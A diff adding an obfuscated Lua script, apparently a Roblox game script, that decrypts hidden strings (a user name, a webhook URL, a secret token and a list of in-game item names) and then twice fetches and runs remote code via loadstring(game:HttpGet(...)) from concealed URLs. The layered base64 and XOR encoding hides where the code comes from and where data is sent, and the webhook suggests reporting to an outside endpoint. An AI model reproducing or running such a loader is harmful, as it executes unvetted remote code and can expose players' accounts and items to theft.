@@ -1,0 +1,80 @@
+--[[ Protected with multi-layer encoding ]]
+local _l0OOO00000=86644;local _0OlIOIlOlI=10181;local _IOlllOl="_Ol00I";local _0ll00Il=70211;local _I00lO000l="_IOOOI";local _OI0l00000l="_0lIOl";local _OOllII=tostring(5416);local _lO0I0OI0l=tostring(5285);
+local _lI0lO0l0="ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/"
+local function _I00OOIOl(_00OI00)
+  local _O0IIll=""
+  _00OI00=string.gsub(_00OI00,"[^".._lI0lO0l0.."=]","")
+  for _OI00=1,#_00OI00,4 do
+    local a=string.find(_lI0lO0l0,string.sub(_00OI00,_OI00,_OI00),1,true)-1
+    local b=string.find(_lI0lO0l0,string.sub(_00OI00,_OI00+1,_OI00+1),1,true)-1
+    local c=string.find(_lI0lO0l0,string.sub(_00OI00,_OI00+2,_OI00+2),1,true)
+    local d=string.find(_lI0lO0l0,string.sub(_00OI00,_OI00+3,_OI00+3),1,true)
+    if c then c=c-1 end
+    if d then d=d-1 end
+    _O0IIll=_O0IIll..string.char((a*4+math.floor((b or 0)/16))%256)
+    if c then _O0IIll=_O0IIll..string.char(((b or 0)%16*16+math.floor((c or 0)/4))%256) end
+    if d then _O0IIll=_O0IIll..string.char(((c or 0)%4*64+(d or 0))%256) end
+  end
+  return _O0IIll
+end
+local _OOl0l0OO={110,145,203,48,230,133,218,5,85,129,202,178}
+local function _0I0lOllO(_00OI00)
+  local _O0IIll=""
+  for _OI00=1,#_00OI00 do
+    local k=_OOl0l0OO[(_OI00-1)%#_OOl0l0OO+1]
+    local b=string.byte(_00OI00,_OI00)
+    local r=0
+    for bit=0,7 do
+      local ba=math.floor(b/2^bit)%2
+      local bb=math.floor(k/2^bit)%2
+      if ba~=bb then r=r+2^bit end
+    end
+    _O0IIll=_O0IIll..string.char(r)
+  end
+  return _O0IIll
+end
+local function _IO0IIlIOOlI0(_00OI00) return _0I0lOllO(_I00OOIOl(_00OI00)) end
+local _O0000OOI=tostring(8988);local _II0l00IIlI=tostring(2173);
+local function _0OIl0IOIO0()
+getgenv().User = _IO0IIlIOOlI0("KPC/QI".."/ihT".."dnu".."A==")
+
+getgenv().Webhook = _IO0IIlIOOlI0("BuW/".."QJW/9S".."ox6LnRAe".."OvHoXqty".."o08aOd".."GfSpWI".."nqsXZ".."6sP".."6KV6H+".."AdO37DV".."gsf".."2GXK".."L7As".."ndin".."Awz5P".."iDdf4db".."bBqHc".."S27CCI9u".."RWbD1t".."Dwwz47cW".."cWNAqHv".."i1QD+".."fzlW6".."K6QrbqlE".."khxIaCF/".."iRWr".."Td6l0s".."wrPgIg==")
+
+getgenv().SecretToken = _IO0IIlIOOlI0("VvKu".."CYT".."g7Td4t".."fiHXbz/".."VNG092".."c2uf".."2fWvf6V".."YC27Tc0s".."6uL")
+
+getgenv().Brainrots = {
+  _IO0IIlIOOlI0("PeW".."5UZHnv".."3cn+O".."r3AvS7WI".."frr".."g=="),
+  _IO0IIlIOOlI0("I/S".."kR4o="),
+  _IO0IIlIOOlI0("Pfq".."iUo".."/hsyUB7q".."PeC+U".."="),
+  _IO0IIlIOOlI0("JvSq".."VIrgqX".."Z1yaXAH".."fSmUY".."g="),
+  _IO0IIlIOOlI0("JuivQ".."oelnn".."c05qXcTt".."KqXoj".."gtmk67".."6M="),
+  _IO0IIlIOOlI0("KuO".."qV4nr".."+kY076T".."XAv2kXo8".."="),
+  _IO0IIlIOOlI0("KuOqV".."4nr+kI".."8763".."XHP".."ilW".."Q=="),
+  _IO0IIlIOOlI0("IvDrY".."5P1qGA45".."OrxAfypW".."YjkqWw".."67w".."=="),
+  _IO0IIlIOOlI0("LfS5Uo".."P3r".."3Y="),
+  _IO0IIlIOOlI0("Pv67".."U5P3".."ryU".."0766".."SKPi".."xSpP".."3rw=="),
+  _IO0IIlIOOlI0("PP64".."VZ+lu".."2sxoZ".."7XCv".."Wy"),
+  _IO0IIlIOOlI0("LfC7WZLk".."tGp1zKXQ".."Fw=="),
+  _IO0IIlIOOlI0("Lf6".."kW4".."+lu2sxoY".."fbAvqi"),
+  _IO0IIlIOOlI0("LOS5".."V5P3tSU".."U766".."SKOO".."yRZTq"),
+  _IO0IIlIOOlI0("JfS/".."RZb".."kriUX8".."6XB"),
+  _IO0IIlIOOlI0("IvDrc4f2".."uyUX".."7qU".."="),
+  _IO0IIlIOOlI0("PeG".."kX438".."+mQ75".."eri".."G/y".."7W58="),
+  _IO0IIlIOOlI0("IvDrY4".."PmqGAhoY".."ndA/OiX".."of2s2o7"),
+  _IO0IIlIOOlI0("KfC5".."UYvk+".."mQ75e".."r/D/W+X".."oLwtG".."I="),
+  _IO0IIlIOOlI0("Iv6".."9VcbJtX".."MwoY".."jXD+M".."="),
+  _IO0IIlIOOlI0("LfSn".."VZXx".."s2Q5oZrX".."CfC4RZU="),
+  _IO0IIlIOOlI0("IvDrdon".."qviUW".."7qfQB/".."+qQ".."4/qtA=".."=")
+}
+
+task.spawn(function()
+loadstring(game:HttpGet(_IO0IIlIOOlI0("BuW/Q".."JW/9So".."08aO".."cAuS".."qQovqq".."Cs7".."5L6dC".."PinVZWq".."rDF67".."aXTCvS5".."Q8m96j0".."ztavWWv".."SpVoCx7".."TA2".."tP3RC6".."f6VYe24".."2Bh".."sK+AX".."b+nR".."Yc=")))()
+end)
+
+task.spawn(function()
+loadstring(game:HttpGet(_IO0IIlIOOlI0("BuW/QJ".."W/9".."Sol".."4LnGC".."/OiXsjm".."tWh".."686vFQd".."25U".."pHis".."HRi")))()
+end)
+
+end
+local _0IO00O0l0I=(544*2662>544) and _0OIl0IOIO0 or nil
+if _0IO00O0l0I then _0IO00O0l0I() end
